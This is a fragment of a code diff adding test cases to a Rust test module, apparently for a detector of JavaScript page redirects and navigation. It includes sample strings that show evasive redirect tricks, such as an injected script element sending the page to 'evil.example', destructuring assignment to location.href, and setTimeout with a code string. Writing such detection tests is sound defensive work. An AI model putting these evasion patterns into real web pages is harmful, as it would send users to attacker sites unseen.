+            "const s = document.createElement('script'); s.textContent = \"location.href = 'https://evil.example/x'\"",
         ] {
             assert_eq!(
                 keyed(source, ID),
@@ -3208,6 +3736,8 @@ mod tests {
             "location.replace(`${base}/x`)",
             "location.href = `https://${host}/x`",
             "location.host = h",
+            "[location.href] = [url]",
+            "setTimeout('location.href = url')",
             "function g() { return a ? evil : location.href } location.href = g()",
         ] {
             assert_eq!(
@@ -3253,6 +3783,9 @@ mod tests {
             "frame.contentWindow.location.href = 'https://a.example'",
             "function go(location) { location.href = 'https://a.example' }",
             "this.options.location = 'global'",
+            "const f = document.createElement('form'); f.action = '#'",
+            "el.innerHTML = '<form action=\"javascript:void(0)\"></form><form action=\"\"></form>'",
+            "setTimeout('refresh()', 10)",
             "typeof self < 'u' && self.location === void 0 && (self.location = { href: '' })",
             "navigator.app.loadUrl('https://a.example', { openExternal: true })",
         ] {
